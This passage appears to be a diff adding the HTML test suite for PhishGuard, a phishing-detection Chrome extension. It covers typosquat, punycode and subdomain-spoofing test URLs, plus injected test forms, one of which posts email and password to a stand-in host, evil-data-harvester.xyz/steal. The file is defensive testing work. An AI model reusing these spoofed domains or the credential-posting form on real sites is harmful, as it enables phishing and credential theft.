@@ -1,0 +1,474 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>PhishGuard — Test Suite</title>
+<style>
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
+:root{
+  --bg:#0a0f1e;--surface:#111827;--card:#1a2236;--border:#1e3a5f;
+  --accent:#3b82f6;--danger:#ef4444;--warning:#f97316;--safe:#22c55e;
+  --text:#e2e8f0;--muted:#64748b;--yellow:#f59e0b;--purple:#8b5cf6;
+}
+body{background:var(--bg);color:var(--text);font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',sans-serif;font-size:14px;line-height:1.6;min-height:100vh}
+.header{background:linear-gradient(135deg,#0f172a,#1e293b);border-bottom:1px solid var(--border);padding:24px 32px;display:flex;align-items:center;gap:16px}
+.header-icon{font-size:36px}
+.header h1{font-size:24px;font-weight:800;margin-bottom:2px}
+.header h1 span{color:var(--danger)}
+.header p{color:var(--muted);font-size:13px}
+.main{max-width:1080px;margin:0 auto;padding:28px 24px 60px}
+.section-title{font-size:11px;font-weight:700;letter-spacing:.12em;text-transform:uppercase;color:var(--accent);margin:28px 0 12px}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(310px,1fr));gap:12px;margin-bottom:8px}
+.card{background:var(--card);border:1px solid var(--border);border-radius:12px;padding:16px 18px;transition:border-color .2s}
+.card:hover{border-color:rgba(59,130,246,.35)}
+.card-header{display:flex;align-items:center;gap:10px;margin-bottom:8px}
+.card-icon{font-size:20px;flex-shrink:0}
+.card-title{font-weight:700;font-size:13px;flex:1}
+.card-badge{font-size:10px;font-weight:700;padding:2px 7px;border-radius:99px;text-transform:uppercase;white-space:nowrap}
+.badge-danger{background:rgba(239,68,68,.2);color:var(--danger)}
+.badge-warning{background:rgba(249,115,22,.2);color:var(--warning)}
+.badge-info{background:rgba(59,130,246,.2);color:var(--accent)}
+.badge-safe{background:rgba(34,197,94,.2);color:var(--safe)}
+.card-desc{font-size:12px;color:var(--muted);margin-bottom:10px;line-height:1.5}
+.card-expect{font-size:11px;color:#94a3b8;margin-bottom:12px;background:rgba(0,0,0,.25);border-radius:6px;padding:7px 9px;border-left:3px solid var(--border);line-height:1.5}
+.card-expect strong{color:var(--text);display:block;margin-bottom:2px}
+.btn{display:inline-flex;align-items:center;gap:6px;padding:7px 14px;border-radius:7px;font:600 12px sans-serif;cursor:pointer;border:none;text-decoration:none;transition:opacity .15s;white-space:nowrap}
+.btn:hover{opacity:.82}
+.btn-ghost{background:var(--surface);color:var(--text);border:1px solid var(--border)}
+.btn-safe{background:var(--safe);color:#fff}
+.btn-danger{background:var(--danger);color:#fff}
+.btn-warning{background:var(--warning);color:#fff}
+.step-list{display:flex;flex-direction:column;gap:8px}
+.step{display:flex;gap:12px;padding:12px 14px;background:var(--card);border:1px solid var(--border);border-radius:9px}
+.step-num{width:26px;height:26px;border-radius:50%;background:rgba(59,130,246,.15);color:var(--accent);font:700 12px sans-serif;display:flex;align-items:center;justify-content:center;flex-shrink:0;margin-top:1px}
+.step-body{flex:1}
+.step-title{font-weight:700;font-size:13px;margin-bottom:3px}
+.step-desc{font-size:12px;color:var(--muted);line-height:1.5}
+kbd{background:#1e293b;border:1px solid #334155;border-radius:4px;padding:1px 6px;font-family:monospace;font-size:11px;color:#c9d1d9}
+.ic{font-family:monospace;font-size:11px;background:rgba(59,130,246,.1);color:#79c0ff;padding:1px 5px;border-radius:3px}
+.alert{padding:12px 14px;border-radius:8px;font-size:12px;margin-bottom:16px;line-height:1.5}
+.alert-info{background:rgba(59,130,246,.08);border:1px solid rgba(59,130,246,.25);color:#93c5fd}
+.alert-warning{background:rgba(249,115,22,.08);border:1px solid rgba(249,115,22,.25);color:#fdba74}
+.tabs{display:flex;gap:2px;margin-bottom:24px;border-bottom:1px solid var(--border)}
+.tab{padding:10px 16px;font:600 12px sans-serif;cursor:pointer;color:var(--muted);border-bottom:2px solid transparent;margin-bottom:-1px;background:none;border-top:none;border-left:none;border-right:none;transition:all .2s;white-space:nowrap}
+.tab.active{color:var(--accent);border-bottom-color:var(--accent)}
+.tab-content{display:none}.tab-content.active{display:block}
+.progress-bar{height:6px;background:var(--surface);border-radius:99px;overflow:hidden;margin:10px 0 4px}
+.progress-fill{height:100%;background:linear-gradient(90deg,var(--accent),var(--safe));border-radius:99px;transition:width .4s ease;width:0%}
+.score-display{display:flex;align-items:center;gap:16px;padding:16px 20px;background:var(--card);border-radius:12px;border:1px solid var(--border);margin-bottom:20px}
+.score-num{font-size:32px;font-weight:800;color:var(--safe);line-height:1}
+.score-meta{flex:1}
+.score-label{font-size:12px;color:var(--muted);margin-top:3px}
+.checklist{display:flex;flex-direction:column;gap:7px}
+.check-item{display:flex;gap:10px;padding:11px 14px;background:var(--card);border:1px solid var(--border);border-radius:8px;align-items:flex-start;cursor:pointer;user-select:none;transition:border-color .15s}
+.check-item:hover{border-color:rgba(59,130,246,.3)}
+.check-item.done{border-color:rgba(34,197,94,.3);background:rgba(34,197,94,.04)}
+.check-box{width:18px;height:18px;border-radius:4px;border:2px solid var(--border);flex-shrink:0;margin-top:1px;display:flex;align-items:center;justify-content:center;font-size:11px;font-weight:700;transition:all .15s;color:#fff}
+.check-item.done .check-box{background:var(--safe);border-color:var(--safe)}
+.check-text{font-size:13px;flex:1;line-height:1.4}
+.check-sub{font-size:11px;color:var(--muted);margin-top:2px;line-height:1.4}
+.divider{height:1px;background:var(--border);margin:24px 0}
+.injected-form{background:var(--surface);border:2px solid var(--border);border-radius:10px;padding:16px 18px;margin-bottom:12px;transition:border-color .3s}
+.injected-form.flagged{border-color:var(--danger)}
+.form-label{font:700 11px sans-serif;text-transform:uppercase;letter-spacing:.08em;color:var(--muted);margin-bottom:12px;display:flex;align-items:center;gap:8px}
+.fi{padding:8px 10px;border-radius:6px;border:1px solid #334155;background:#0f172a;color:var(--text);font-size:13px;width:100%;margin-bottom:10px;display:block}
+.fi::placeholder{color:#475569}
+.fb{padding:8px 16px;border:none;border-radius:6px;font:600 12px sans-serif;cursor:pointer;color:#fff}
+</style>
+</head>
+<body>
+
+<div class="header">
+  <div class="header-icon">🧪</div>
+  <div>
+    <h1>Phish<span>Guard</span> — Test Suite</h1>
+    <p>Open this file in Chrome after loading the extension. Work through each tab in order.</p>
+  </div>
+</div>
+
+<div class="main">
+
+<div class="tabs">
+  <button class="tab active" onclick="switchTab('setup',this)">① Setup</button>
+  <button class="tab" onclick="switchTab('domain',this)">② Domain Tests</button>
+  <button class="tab" onclick="switchTab('form',this)">③ Form Tests</button>
+  <button class="tab" onclick="switchTab('console',this)">④ Console Check</button>
+  <button class="tab" onclick="switchTab('checklist',this)">⑤ Final Checklist</button>
+</div>
+
+<!-- ═══ SETUP ═══ -->
+<div class="tab-content active" id="tab-setup">
+  <div class="alert alert-info">Complete these steps once before running any tests. Takes about 2 minutes.</div>
+
+  <div class="section-title">Installation Steps</div>
+  <div class="step-list">
+    <div class="step"><div class="step-num">1</div><div class="step-body"><div class="step-title">Unzip the extension</div><div class="step-desc">Unzip <span class="ic">phishguard-extension.zip</span> anywhere. You should get a folder called <span class="ic">phishguard/</span> containing <span class="ic">manifest.json</span>.</div></div></div>
+    <div class="step"><div class="step-num">2</div><div class="step-body"><div class="step-title">Open Chrome extensions page</div><div class="step-desc">Type <kbd>chrome://extensions</kbd> in the address bar and press Enter.</div></div></div>
+    <div class="step"><div class="step-num">3</div><div class="step-body"><div class="step-title">Enable Developer mode</div><div class="step-desc">Toggle <strong>Developer mode</strong> ON in the top-right corner. New buttons will appear: "Load unpacked", "Pack extension", "Update".</div></div></div>
+    <div class="step"><div class="step-num">4</div><div class="step-body"><div class="step-title">Load unpacked</div><div class="step-desc">Click <strong>Load unpacked</strong> → select the <span class="ic">phishguard/</span> folder (the one that contains manifest.json directly inside it, not a parent folder).</div></div></div>
+    <div class="step"><div class="step-num">5</div><div class="step-body"><div class="step-title">Pin the badge</div><div class="step-desc">Click the 🧩 puzzle piece icon in Chrome's toolbar → find PhishGuard → click the 📌 pin. The shield badge will now be permanently visible.</div></div></div>
+    <div class="step"><div class="step-num">6</div><div class="step-body"><div class="step-title">Open this test file</div><div class="step-desc">Drag <span class="ic">phishguard-test-pages/index.html</span> into Chrome, or press <kbd>Ctrl+O</kbd> / <kbd>Cmd+O</kbd> and browse to it.</div></div></div>
+  </div>
+
+  <div class="divider"></div>
+  <div class="section-title">Sanity Checks Before Testing</div>
+  <div class="grid">
+    <div class="card">
+      <div class="card-header"><div class="card-icon">🏠</div><div class="card-title">Badge on this test page</div><div class="card-badge badge-safe">Expect: ✓ Green</div></div>
+      <div class="card-desc">This is a local file:// page. PhishGuard should show a green ✓ badge with score 0.</div>
+      <div class="card-expect"><strong>What to check:</strong> Badge shows ✓ green. Click it — popup shows "Safe", score 0/100, no findings listed.</div>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">🌐</div><div class="card-title">Badge on google.com</div><div class="card-badge badge-safe">Expect: ✓ Green</div></div>
+      <div class="card-desc">google.com is in the trusted list. The early-return kicks in before any scoring even runs.</div>
+      <div class="card-expect"><strong>What to check:</strong> Badge is green ✓, popup score 0/100, "Safe" label, zero findings.</div>
+      <a href="https://google.com" target="_blank" class="btn btn-safe">Open google.com →</a>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">⚙️</div><div class="card-title">No errors in extensions page</div><div class="card-badge badge-info">Visual check</div></div>
+      <div class="card-desc">Go to <kbd>chrome://extensions</kbd>. The PhishGuard card must show "Enabled" with no red error badge and no "Errors" button.</div>
+      <div class="card-expect"><strong>If you see Errors:</strong> Click it to read the message. The most common issue is selecting the wrong folder when loading.</div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ DOMAIN TESTS ═══ -->
+<div class="tab-content" id="tab-domain">
+  <div class="alert alert-warning">⚠️ These links open real URLs in new tabs to test detection. The suspicious-looking domains either don't exist or are well-known test patterns — none will load harmful content. Watch the badge change as each tab loads.</div>
+
+  <div class="section-title">🔴 Should trigger DANGER (score ≥ 60) — red ✕ badge</div>
+  <div class="grid">
+    <div class="card">
+      <div class="card-header"><div class="card-icon">🔤</div><div class="card-title">paypall.com — double-L typosquat</div><div class="card-badge badge-danger">Danger</div></div>
+      <div class="card-desc">Edit distance 1 from paypal.com. Levenshtein + similarity check fires → +70.</div>
+      <div class="card-expect"><strong>Badge:</strong> ✕ Red &nbsp;|&nbsp; <strong>Score:</strong> ≥70 &nbsp;|&nbsp; <strong>Finding:</strong> lookalike_domain</div>
+      <button class="btn btn-ghost" onclick="window.open('https://paypall.com','_blank')">Open paypall.com →</button>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">🔢</div><div class="card-title">paypa1.com — l replaced with 1</div><div class="card-badge badge-danger">Danger</div></div>
+      <div class="card-desc">After homoglyph normalisation both become "paypal", distance = 1 → +70 lookalike.</div>
+      <div class="card-expect"><strong>Badge:</strong> ✕ Red &nbsp;|&nbsp; <strong>Finding:</strong> lookalike_domain</div>
+      <button class="btn btn-ghost" onclick="window.open('https://paypa1.com','_blank')">Open paypa1.com →</button>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">🏷️</div><div class="card-title">paypal.com.evil-site.xyz</div><div class="card-badge badge-danger">Danger</div></div>
+      <div class="card-desc">Real domain is evil-site.xyz. "paypal" is only in the subdomain — the #1 phishing kit pattern.</div>
+      <div class="card-expect"><strong>Badge:</strong> ✕ Red &nbsp;|&nbsp; <strong>Findings:</strong> brand_in_subdomain (+50) + suspicious_tld (+25) = 75</div>
+      <button class="btn btn-ghost" onclick="window.open('https://paypal.com.evil-site.xyz','_blank')">Open subdomain trick →</button>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">🔢</div><div class="card-title">185.220.101.1 — raw IP</div><div class="card-badge badge-warning">Warning</div></div>
+      <div class="card-desc">No hostname — bare IP address. Legitimate services never do this.</div>
+      <div class="card-expect"><strong>Badge:</strong> ⚠ Orange &nbsp;|&nbsp; <strong>Score:</strong> 40 &nbsp;|&nbsp; <strong>Finding:</strong> ip_address</div>
+      <button class="btn btn-ghost" onclick="window.open('http://185.220.101.1','_blank')">Open raw IP →</button>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">🔡</div><div class="card-title">xn--pypal-4ve.com — punycode IDN</div><div class="card-badge badge-danger">Danger</div></div>
+      <div class="card-desc">Punycode for "рaypal.com" with a Cyrillic р. Lookalike of paypal.com (+70), homoglyph (+45) and punycode (+35) all fire → capped at 100.</div>
+      <div class="card-expect"><strong>Badge:</strong> ✕ Red &nbsp;|&nbsp; <strong>Score:</strong> 100 &nbsp;|&nbsp; <strong>Findings:</strong> lookalike_domain + homoglyph + punycode</div>
+      <button class="btn btn-ghost" onclick="window.open('https://xn--pypal-4ve.com','_blank')">Open punycode →</button>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">🕸️</div><div class="card-title">Deep subdomain + credentials</div><div class="card-badge badge-warning">Warning</div></div>
+      <div class="card-desc">login.verify.secure.account.badsite.com — 4 subdomain levels plus credential keywords in the domain.</div>
+      <div class="card-expect"><strong>Badge:</strong> ⚠ Orange &nbsp;|&nbsp; <strong>Score:</strong> 35 &nbsp;|&nbsp; <strong>Findings:</strong> deep_subdomain + credential_keywords</div>
+      <button class="btn btn-ghost" onclick="window.open('https://login.verify.secure.account.badsite.com','_blank')">Open deep subdomain →</button>
+    </div>
+  </div>
+
+  <div class="section-title">🟡 Should trigger LOW (score 10–29) — yellow ! badge</div>
+  <div class="grid">
+    <div class="card">
+      <div class="card-header"><div class="card-icon">🌐</div><div class="card-title">somenewsite.tk — TLD only</div><div class="card-badge badge-info">Low Risk</div></div>
+      <div class="card-desc">Random domain on .tk — nothing else suspicious. Only the TLD penalty fires.</div>
+      <div class="card-expect"><strong>Badge:</strong> ! Yellow &nbsp;|&nbsp; <strong>Score:</strong> 25 &nbsp;|&nbsp; <strong>Finding:</strong> suspicious_tld only</div>
+      <button class="btn btn-ghost" onclick="window.open('https://somenewsite.tk','_blank')">Open .tk domain →</button>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">🔑</div><div class="card-title">secure-login-update.com</div><div class="card-badge badge-info">Low Risk</div></div>
+      <div class="card-desc">Domain name contains "login", "secure", "update" — three credential keywords in the domain itself.</div>
+      <div class="card-expect"><strong>Badge:</strong> ! Yellow &nbsp;|&nbsp; <strong>Score:</strong> 15 &nbsp;|&nbsp; <strong>Finding:</strong> credential_keywords</div>
+      <button class="btn btn-ghost" onclick="window.open('https://secure-login-update.com','_blank')">Open keyword domain →</button>
+    </div>
+  </div>
+
+  <div class="section-title">✅ Should be SAFE (score 0) — verify trusted list</div>
+  <div class="grid">
+    <div class="card">
+      <div class="card-header"><div class="card-icon">✅</div><div class="card-title">github.com</div><div class="card-badge badge-safe">Safe</div></div>
+      <div class="card-expect"><strong>Badge:</strong> ✓ Green &nbsp;|&nbsp; Score 0 &nbsp;|&nbsp; No findings</div>
+      <a href="https://github.com" target="_blank" class="btn btn-safe">Open →</a>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">✅</div><div class="card-title">linkedin.com</div><div class="card-badge badge-safe">Safe</div></div>
+      <div class="card-expect"><strong>Badge:</strong> ✓ Green &nbsp;|&nbsp; Score 0 &nbsp;|&nbsp; No findings</div>
+      <a href="https://linkedin.com" target="_blank" class="btn btn-safe">Open →</a>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">✅</div><div class="card-title">hdfcbank.com — India trusted list</div><div class="card-badge badge-safe">Safe</div></div>
+      <div class="card-expect"><strong>Badge:</strong> ✓ Green &nbsp;|&nbsp; Score 0 &nbsp;|&nbsp; No findings (expanded list check)</div>
+      <a href="https://hdfcbank.com" target="_blank" class="btn btn-safe">Open →</a>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ FORM TESTS ═══ -->
+<div class="tab-content" id="tab-form">
+  <div class="alert alert-info">ℹ️ These buttons inject test forms directly into this page. PhishGuard's MutationObserver picks them up within milliseconds. Watch the badge and then open the popup to verify findings were recorded.</div>
+
+  <div class="section-title">Form Injection Tests</div>
+  <div class="grid">
+    <div class="card">
+      <div class="card-header"><div class="card-icon">📤</div><div class="card-title">External action form</div><div class="card-badge badge-danger">Expect: red outline + finding</div></div>
+      <div class="card-desc">Form action posts to evil-data-harvester.xyz — a completely different domain from this page.</div>
+      <div class="card-expect"><strong>Expected:</strong> Red outline around injected form · Badge score increases · Popup shows form_external_action finding</div>
+      <button class="btn btn-danger" onclick="injectExternalForm()">⬇ Inject External Form</button>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">🔓</div><div class="card-title">Mixed-content form</div><div class="card-badge badge-warning">Expect: warning finding</div></div>
+      <div class="card-desc">HTTPS page with a form whose action= is http:// — credentials travel in plaintext on the network.</div>
+      <div class="card-expect"><strong>Expected:</strong> Badge bumps · Popup shows mixed_content_form finding</div>
+      <button class="btn btn-warning" onclick="injectMixedForm()">⬇ Inject Mixed-Content Form</button>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">⌨️</div><div class="card-title">Autocomplete-off form</div><div class="card-badge badge-warning">Expect: low finding</div></div>
+      <div class="card-desc">All password fields have autocomplete="off". Cloned phishing pages do this so password managers don't offer to fill saved credentials (which would reveal the domain mismatch).</div>
+      <div class="card-expect"><strong>Expected:</strong> Badge bumps · Popup shows autocomplete_disabled finding</div>
+      <button class="btn btn-ghost" onclick="injectAutocompleteOffForm()">⬇ Inject Autocomplete-Off Form</button>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">👻</div><div class="card-title">Hidden credential fields</div><div class="card-badge badge-warning">Expect: warning finding</div></div>
+      <div class="card-desc">Form has hidden inputs named "password", "account", "credential_token" — used by phishing kits to harvest extra data silently.</div>
+      <div class="card-expect"><strong>Expected:</strong> Badge bumps · Popup shows suspicious_hidden_fields finding</div>
+      <button class="btn btn-ghost" onclick="injectHiddenFieldsForm()">⬇ Inject Hidden Fields Form</button>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">✅</div><div class="card-title">Legitimate clean form</div><div class="card-badge badge-safe">Expect: ZERO findings</div></div>
+      <div class="card-desc">Same-origin action, HTTPS, autocomplete enabled, no hidden fields. PhishGuard must produce zero new findings.</div>
+      <div class="card-expect"><strong>Expected:</strong> Badge score does NOT change · No red outline · No new findings in popup</div>
+      <button class="btn btn-safe" onclick="injectCleanForm()">⬇ Inject Clean Form</button>
+    </div>
+    <div class="card">
+      <div class="card-header"><div class="card-icon">🧹</div><div class="card-title">Clear all injected forms</div><div class="card-badge badge-info">Utility</div></div>
+      <div class="card-desc">Removes all test forms from the page. Badge score won't reset (findings are cumulative per session). Reload the page to fully reset.</div>
+      <div class="card-expect"><strong>Tip:</strong> You can also just reload this page to start form tests fresh</div>
+      <button class="btn btn-ghost" onclick="clearForms()">🗑 Clear Forms</button>
+    </div>
+  </div>
+
+  <div id="form-inject-area" style="margin-top:20px"></div>
+</div>
+
+<!-- ═══ CONSOLE ═══ -->
+<div class="tab-content" id="tab-console">
+  <div class="alert alert-info">These steps verify the background service worker is healthy and catch any silent JS errors that wouldn't show in the page itself.</div>
+
+  <div class="section-title">How to open the service worker console</div>
+  <div class="step-list">
+    <div class="step"><div class="step-num">1</div><div class="step-body"><div class="step-title">Go to chrome://extensions</div><div class="step-desc">Open a new tab and navigate to <kbd>chrome://extensions</kbd>.</div></div></div>
+    <div class="step"><div class="step-num">2</div><div class="step-body"><div class="step-title">Click "service worker" link on the PhishGuard card</div><div class="step-desc">In the PhishGuard card you'll see small text: <strong>Inspect views: <u>service worker</u></strong>. Click the blue underlined "service worker" — a DevTools window opens for the background context only.</div></div></div>
+    <div class="step"><div class="step-num">3</div><div class="step-body"><div class="step-title">Open the Console tab in that DevTools window</div><div class="step-desc">Click Console. It should be empty. If you see any red errors, they are listed below with fixes.</div></div></div>
+    <div class="step"><div class="step-num">4</div><div class="step-body"><div class="step-title">Navigate a tab to a suspicious domain and watch</div><div class="step-desc">With service worker console open, go to paypall.com in another tab. No errors should appear in the console — PhishGuard is silent when working correctly.</div></div></div>
+  </div>
+
+  <div class="divider"></div>
+  <div class="section-title">Common errors and what they mean</div>
+  <div class="step-list">
+    <div class="step"><div class="step-num" style="background:rgba(239,68,68,.15);color:var(--danger)">!</div><div class="step-body"><div class="step-title" style="color:var(--danger)">Could not load file: background/service-worker.js</div><div class="step-desc">You selected the wrong folder when loading. Re-load the extension and select the inner <span class="ic">phishguard/</span> folder that contains manifest.json directly inside it.</div></div></div>
+    <div class="step"><div class="step-num" style="background:rgba(239,68,68,.15);color:var(--danger)">!</div><div class="step-body"><div class="step-title" style="color:var(--danger)">Cannot read properties of undefined (reading 'sendMessage')</div><div class="step-desc">Content script running before the service worker registered on first install. Harmless — reload the page tab and it resolves.</div></div></div>
+    <div class="step"><div class="step-num" style="background:rgba(239,68,68,.15);color:var(--danger)">!</div><div class="step-body"><div class="step-title" style="color:var(--danger)">Unchecked runtime.lastError: Could not establish connection</div><div class="step-desc">Normal on page navigations. The content script tries to message a tab that just closed or navigated away. Safe to ignore during testing.</div></div></div>
+    <div class="step"><div class="step-num" style="background:rgba(34,197,94,.15);color:var(--safe)">✓</div><div class="step-body"><div class="step-title" style="color:var(--safe)">Empty console = everything working</div><div class="step-desc">PhishGuard does not log anything unless something breaks. A clean empty console means the service worker is healthy.</div></div></div>
+  </div>
+
+  <div class="divider"></div>
+  <div class="section-title">Check content script in page DevTools</div>
+  <div class="step-list">
+    <div class="step"><div class="step-num">1</div><div class="step-body"><div class="step-title">Press F12 on a dangerous page</div><div class="step-desc">Navigate to paypall.com, then press <kbd>F12</kbd> to open DevTools. Go to the Elements tab.</div></div></div>
+    <div class="step"><div class="step-num">2</div><div class="step-body"><div class="step-title">Look for the warning banner element</div><div class="step-desc">At the very top of the <span class="ic">&lt;body&gt;</span> tag you should see <span class="ic">&lt;div id="phishguard-banner"&gt;</span>. This confirms the content script injected the banner successfully.</div></div></div>
+    <div class="step"><div class="step-num">3</div><div class="step-body"><div class="step-title">Check for red-outlined forms (on form test page)</div><div class="step-desc">After injecting an external-action form on the Form Tests tab, open Elements and look at the injected <span class="ic">&lt;form&gt;</span> element. Its inline style should contain <span class="ic">outline: 3px solid rgb(239, 68, 68)</span>.</div></div></div>
+  </div>
+</div>
+
+<!-- ═══ CHECKLIST ═══ -->
+<div class="tab-content" id="tab-checklist">
+  <div class="score-display">
+    <div>
+      <div class="score-num" id="scoreNum">0 / 22</div>
+      <div class="score-label">tests verified</div>
+    </div>
+    <div class="score-meta">
+      <div class="progress-bar"><div class="progress-fill" id="progressFill"></div></div>
+      <div id="scoreMsg" style="font-size:11px;color:var(--muted)">Click each item as you verify it</div>
+    </div>
+  </div>
+
+  <div class="checklist" id="checklist">
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Extension card appears at chrome://extensions with no error badge<div class="check-sub">Status toggle is blue (enabled). No red "Errors" button on the card.</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Shield badge is visible and pinned in the Chrome toolbar<div class="check-sub">Puzzle piece → pin PhishGuard if not already visible</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Badge shows ✓ green on google.com — score 0, no findings<div class="check-sub">Trusted-domain early return is working — no scoring runs at all</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Badge shows ✓ green on github.com — score 0, no findings<div class="check-sub">Multiple entries in trusted list are recognised</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Badge shows ✓ green on hdfcbank.com — score 0, no findings<div class="check-sub">Expanded trusted list (India banks) is working</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Popup opens correctly on a trusted site and renders the risk card<div class="check-sub">Click badge on google.com — see "Safe" label, score bar at 0%, findings tab empty</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">paypall.com shows red ✕ badge, score ≥70, lookalike_domain finding<div class="check-sub">Levenshtein algorithm and memoised cache are functioning</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">paypal.com.evil-site.xyz shows red ✕ badge, brand_in_subdomain finding<div class="check-sub">Subdomain brand-spoofing detection working</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">somenewsite.tk shows yellow ! badge, suspicious_tld finding, score 25<div class="check-sub">TLD-only check fires correctly without false upgrade to danger</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Warning banner slides in from top on a danger-level page<div class="check-sub">Red banner with headline, detail text, risk score, and × dismiss button</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Banner × dismiss button removes the banner and resets page padding<div class="check-sub">Page content doesn't stay pushed down after dismissal</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Popup Findings tab lists all signals with type label and detail text<div class="check-sub">Each finding row shows its icon, type name, and the full human-readable description</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Form test: External-action form gets red outline injected around it<div class="check-sub">Inject External Form on Form Tests tab — look for the red border on the form element</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Form test: form_external_action appears in popup after injection<div class="check-sub">Click badge after injecting — the new finding appears immediately in the popup</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Form test: autocomplete_disabled finding appears for autocomplete-off form<div class="check-sub">Inject Autocomplete-Off Form → open popup → finding is listed</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Form test: clean form produces ZERO new findings<div class="check-sub">Inject Clean Form → badge score does NOT increase → no new findings → no red outline</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">History tab in popup shows previously flagged sites<div class="check-sub">After visiting dangerous domains, popup → History tab → entries are listed with timestamps</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">History entries show correct risk level pill and score<div class="check-sub">Danger = red pill, Warning = orange pill, Low = yellow pill, correct score number</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Settings: toggling notifications off suppresses desktop alerts<div class="check-sub">Toggle off → navigate to a danger-level domain → no OS notification fires</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Settings: Clear History removes all entries from History tab<div class="check-sub">Settings tab → Clear History → switch to History tab → empty state ("No threats logged yet")</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">Badge resets correctly when navigating from a dangerous site to google.com<div class="check-sub">Badge turns green, popup score clears — per-page fresh state on every navigation</div></div></div>
+    <div class="check-item" onclick="toggleCheck(this)"><div class="check-box"></div><div class="check-text">No errors in service worker console (chrome://extensions → service worker → Console tab)<div class="check-sub">Console is empty or has only harmless "lastError" connection messages</div></div></div>
+  </div>
+</div>
+
+</div>
+
+<script>
+function switchTab(id, btn) {
+  document.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+  document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+  document.getElementById('tab-' + id).classList.add('active');
+  if (btn) btn.classList.add('active');
+}
+
+// ── Form injection ────────────────────────────────────────────────────────────
+function mkForm(title, badgeText, badgeColor, inner) {
+  const wrap = document.createElement('div');
+  wrap.className = 'injected-form';
+  wrap.innerHTML = `
+    <div class="form-label">
+      <span style="background:${badgeColor}20;color:${badgeColor};padding:2px 8px;border-radius:99px;font-size:10px;font-weight:700">${badgeText}</span>
+      ${title}
+    </div>
+    ${inner}
+  `;
+  document.getElementById('form-inject-area').appendChild(wrap);
+  // Watch for PhishGuard applying outline to the inner form
+  const form = wrap.querySelector('form');
+  if (form) {
+    const obs = new MutationObserver(() => {
+      if (form.style.outline) wrap.classList.add('flagged');
+    });
+    obs.observe(form, { attributes: true, attributeFilter: ['style'] });
+  }
+}
+
+function injectExternalForm() {
+  mkForm('External Action → evil-data-harvester.xyz', 'DANGER', '#ef4444', `
+    <form action="https://evil-data-harvester.xyz/steal" method="POST">
+      <input class="fi" type="email" name="email" placeholder="Email" autocomplete="email">
+      <input class="fi" type="password" name="password" placeholder="Password" autocomplete="current-password">
+      <button class="fb" style="background:#ef4444" type="submit">Log In</button>
+    </form>
+    <p style="font-size:11px;color:var(--muted);margin-top:8px">👆 Posts to evil-data-harvester.xyz — PhishGuard should draw a red outline on this form</p>
+  `);
+}
+
+function injectMixedForm() {
+  mkForm('Mixed Content — http:// action on https:// page', 'WARNING', '#f97316', `
+    <form action="http://insecure-login-target.com/auth" method="POST">
+      <input class="fi" type="text" name="username" placeholder="Username" autocomplete="username">
+      <input class="fi" type="password" name="password" placeholder="Password" autocomplete="current-password">
+      <button class="fb" style="background:#f97316" type="submit">Sign In</button>
+    </form>
+    <p style="font-size:11px;color:var(--muted);margin-top:8px">👆 action= is http:// while this page is https:// → mixed_content_form finding</p>
+  `);
+}
+
+function injectAutocompleteOffForm() {
+  mkForm('Autocomplete Disabled on all password fields', 'WARNING', '#f97316', `
+    <form action="/login" method="POST">
+      <input class="fi" type="email" name="email" placeholder="Email" autocomplete="off">
